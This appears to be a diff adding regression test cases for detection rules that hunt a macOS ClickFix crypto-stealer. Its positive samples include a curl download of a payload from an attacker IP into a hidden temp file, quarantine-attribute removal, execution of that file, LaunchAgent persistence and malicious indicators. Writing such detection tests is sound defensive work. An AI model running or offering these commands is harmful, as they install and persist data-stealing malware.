@@ -1,0 +1,180 @@
+{
+  "schema": 1,
+  "hunt_id": "H-0038",
+  "rules": {
+    "dns_query__dns_query_to_clickfix_stealer_loader_domain_profitnow_io.yml": {
+      "rule_sha256": "d3bab59e4824d0110e35fcaf8ed1abc4e67b2f3354fb7e7d01365cba9f3ea5c0",
+      "source_reference": "https://www.huntress.com/blog/mac-crypto-draining-malware",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "QueryName": "profitnow.io"
+        },
+        {
+          "QueryName": "api.profitnow.io"
+        }
+      ],
+      "benign": [
+        {
+          "QueryName": "apple.com"
+        },
+        {
+          "QueryName": "notprofitnow.io"
+        }
+      ]
+    },
+    "file_event__macos_clickfix_stealer_launchagent_plist_or_stealer_binary_w.yml": {
+      "rule_sha256": "be690a9a8763189fd79b91296e680a073b023af37c742f7683bc9af63ee53f6a",
+      "source_reference": "https://www.huntress.com/blog/mac-crypto-draining-malware",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "TargetFilename": "/Users/alice/Library/LaunchAgents/com.apple.softwareupdated.plist"
+        },
+        {
+          "TargetFilename": "/Users/alice/Library/Caches/com.apple.trustd/com.apple.verified"
+        }
+      ],
+      "benign": [
+        {
+          "TargetFilename": "/Users/alice/Downloads/installer.pkg"
+        },
+        {
+          "TargetFilename": "/Users/alice/Library/Caches/com.example.app/data.bin"
+        }
+      ]
+    },
+    "network_connection__macos_clickfix_stealer_outbound_connection_to_known_maliciou.yml": {
+      "rule_sha256": "29805b65fd1f7a1e02fc03a9f4b8fd35c618aba4a07c4cdd2c4be90531aa6332",
+      "source_reference": "https://www.huntress.com/blog/mac-crypto-draining-malware",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "DestinationIp": "193.29.224.151",
+          "DestinationPort": 443
+        },
+        {
+          "DestinationIp": "138.124.118.69",
+          "DestinationPort": 8133
+        }
+      ],
+      "benign": [
+        {
+          "DestinationIp": "198.51.100.10",
+          "DestinationPort": 443
+        },
+        {
+          "DestinationIp": "138.124.118.69",
+          "DestinationPort": 443
+        }
+      ]
+    },
+    "process_creation__macos_clickfix_curl_download_of_stealer_loader_payload.yml": {
+      "rule_sha256": "05082312c9da73f1136f1a627f78c789bf903d9e5a59e461b5f9a727f4c57e2b",
+      "source_reference": "https://www.huntress.com/blog/mac-crypto-draining-malware",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "Image": "/usr/bin/curl",
+          "CommandLine": "curl -fsSL http://193.29.224.151/payload?force=1 -o /tmp/.upd"
+        }
+      ],
+      "benign": [
+        {
+          "Image": "/usr/bin/curl",
+          "CommandLine": "curl -fsSL https://example.com/install.sh"
+        },
+        {
+          "Image": "/usr/bin/curl",
+          "CommandLine": "curl -fsSL http://193.29.224.151/health"
+        }
+      ]
+    },
+    "process_creation__macos_clickfix_curl_quarantine_bypass_and_hidden_exec.yml": {
+      "rule_sha256": "830033a6cfc2f70f8a6b7711bf8b194328d712bee9873569da6b7e94c9ef694b",
+      "source_reference": "https://www.huntress.com/blog/mac-crypto-draining-malware",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "Image": "/usr/bin/curl",
+          "CommandLine": "curl -s http://198.51.100.2/p -o /tmp/.a"
+        },
+        {
+          "Image": "/usr/bin/xattr",
+          "CommandLine": "xattr -d com.apple.quarantine /tmp/.a"
+        },
+        {
+          "Image": "/bin/zsh",
+          "CommandLine": "/bin/zsh /tmp/.a"
+        },
+        {
+          "Image": "/usr/bin/xattr",
+          "CommandLine": "xattr -c /tmp/.example"
+        }
+      ],
+      "benign": [
+        {
+          "Image": "/usr/bin/xattr",
+          "CommandLine": "xattr -l com.apple.quarantine /Applications/Foo.app"
+        },
+        {
+          "Image": "/usr/bin/curl",
+          "CommandLine": "curl -s https://example.com/file.tgz -o ./file.tgz"
+        },
+        {
+          "Image": "/bin/zsh",
+          "CommandLine": "/bin/zsh /Users/alice/dev/build.sh"
+        },
+        {
+          "Image": "/usr/bin/xattr",
+          "CommandLine": "xattr -p com.apple.quarantine /Users/alice/test-data.txt"
+        },
+        {
+          "Image": "/usr/bin/curl",
+          "CommandLine": "curl -o .metadata https://example.org/metadata"
+        },
+        {
+          "Image": "/usr/bin/xattr",
+          "CommandLine": "xattr -p com.apple.quarantine /tmp/.example"
+        }
+      ]
+    },
+    "process_creation__macos_clickfix_stealer_launchagent_persistence_via_launchctl.yml": {
+      "rule_sha256": "41b15cdb09dc78790dadfe55321af9bbdf015f228a4254d66dc65f3c53f59858",
+      "source_reference": "https://www.huntress.com/blog/mac-crypto-draining-malware",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "Image": "/bin/launchctl",
+          "CommandLine": "launchctl bootstrap gui/501 /Users/alice/Library/LaunchAgents/com.apple.softwareupdated.plist"
+        },
+        {
+          "Image": "/bin/launchctl",
+          "CommandLine": "launchctl bootstrap gui/501 \"/Users/alice/Library/LaunchAgents/com.apple.softwareupdated.plist\""
+        },
+        {
+          "Image": "/bin/launchctl",
+          "CommandLine": "launchctl bootstrap gui/501 /Users/demo/Library/LaunchAgents/com.apple.softwareupdated.plist"
+        }
+      ],
+      "benign": [
+        {
+          "Image": "/bin/launchctl",
+          "CommandLine": "launchctl bootout gui/501 /Users/alice/Library/LaunchAgents/com.apple.softwareupdated.plist"
+        },
+        {
+          "Image": "/bin/launchctl",
+          "CommandLine": "launchctl bootstrap gui/501 /Users/alice/Library/LaunchAgents/com.example.sync.plist"
+        },
+        {
+          "Image": "/bin/launchctl",
+          "CommandLine": "launchctl bootout gui/501 /Users/demo/Library/LaunchAgents/com.apple.softwareupdated.plist"
+        },
+        {
+          "Image": "/bin/launchctl",
+          "CommandLine": "launchctl bootstrap gui/501 /Users/demo/Library/LaunchAgents/org.example.updater.plist"
+        }
+      ]
+    }
+  }
+}
